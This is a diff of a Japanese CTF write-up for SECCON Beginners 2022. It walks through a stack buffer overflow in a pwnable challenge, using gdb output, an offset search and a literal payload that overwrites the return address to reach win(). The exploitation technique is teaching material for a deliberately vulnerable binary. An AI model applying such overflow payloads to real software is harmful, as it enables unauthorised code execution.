@@ -1,4 +1,4 @@
-# CTF情報
+# 大会情報
 - [SECCON BEGINERS 2022](https://score.beginners.azure.noc.seccon.jp/)
 - 2022/6/4 (土) 14:00 JST - 2022/6/5 (日) 14:00 JST
 - 形式: Online / Jeopardy
@@ -132,7 +132,7 @@ for key, value in flag:
 添付のsrc.cを見ると、標準入力から文字列を受け取って、BUFSIZEを超えた分バッファオーバーフローを使って、win()を呼び出すことでフラグを取得できることがすぐに分かる。
 
 win()の先頭アドレスをgdbで確認すると
-0x00000000004011e6であることがわかった。
+0x00000000004011e6であることがわかる。
 ```
 gdb-peda$ pdisass win
 Dump of assembler code for function win:
@@ -142,13 +142,14 @@ Dump of assembler code for function win:
    0x00000000004011f1 <+11>:    mov    esi,0x0
 ```
 
-バッファオーバーフローを使って、
-RBPレジスタの次に、0x00000000004011e6を書き込めれば、win()を呼び出すことができる。
 ![[Pasted image 20220821194654.png]]
 https://eli.thegreenplace.net/2011/09/06/stack-frame-layout-on-x86-64
 
-バッファーが溢れる直前にブレイクポイントを貼って、RBPレジスタまで文字列で埋める方法を探す。
+標準入力から受け取った文字列は、low addressからhigh addressの方向(上図の赤エリア)に格納されていくため、
+RBPレジスタまで適当な文字列を格納させて、その次に0x00000000004011e6を書き込めれば、win()を呼び出すことができる。
 
+RBPレジスタまで何文字の文字列を入力すれば良いか調べる。
+バッファーが溢れる直前にブレイクポイントを貼って、長い文字列を入力しRBPレジスタがどの文字列で埋められているか確認する。
 ```
 gdb-peda$ b *main+143
 gdb-peda$ r
@@ -159,12 +160,13 @@ abcdefghijklmnopqrstuvwxyz0123456789abcdefghijklmnopqrstuvwxyz0123456789
 ![[Pasted image 20220605111738.png]]
 
 RBPレジスタに6789abcdが格納されているため、
-下記文字列でwin()を呼び出せるはず。
+下記文字列でwin()を呼び出せることになる。
 
 「abcdefghijklmnopqrstuvwxyz0123456789abcd + win()リターンアドレス」
 
-win()リターンアドレス = 0x00000000004011e6
-=\xe6\x11\x40\x00\x00\x00\x00\x00
+win()のリターンアドレスをリトルエンディアンで並び替えると以下となる。
+
+win()リターンアドレス = 0x00000000004011e6=\xe6\x11\x40\x00\x00\x00\x00\x00
 
 つまり、下記を打ち込めばOK
 abcdefghijklmnopqrstuvwxyz0123456789abcd\xe6\x11\x40\x00\x00\x00\x00\x00
@@ -203,33 +205,6 @@ if __name__ == "__main__":
 }
 ```
 
-# pwnable - raindrop
-0x00000000004010a0  system@plt
-
-```
-gdb-peda$ i functions
-All defined functions:
-
-Non-debugging symbols:
-0x0000000000401000  _init
-0x0000000000401090  puts@plt
-0x00000000004010a0  system@plt
-0x00000000004010b0  printf@plt
-0x00000000004010c0  alarm@plt
-0x00000000004010d0  read@plt
-0x00000000004010e0  setvbuf@plt
-0x00000000004010f0  _start
-0x0000000000401120  _dl_relocate_static_pie
-0x0000000000401130  deregister_tm_clones
-0x0000000000401160  register_tm_clones
-0x00000000004011a0  __do_global_dtors_aux
-0x00000000004011d0  frame_dummy
-0x00000000004011d6  help
-0x00000000004011ed  main
-0x0000000000401206  vuln
-0x0000000000401277  show_stack
-0x000000000040138d  init
-0x00000000004013f0  __libc_csu_init
-0x0000000000401460  __libc_csu_fini
-0x0000000000401468  _fini
-```
+- (参考)似ている問題
+jerseyctf-2022 [bin]going-over
+https://github.com/njitacm/jerseyctf-2022-challenges/tree/main/bin/going-over
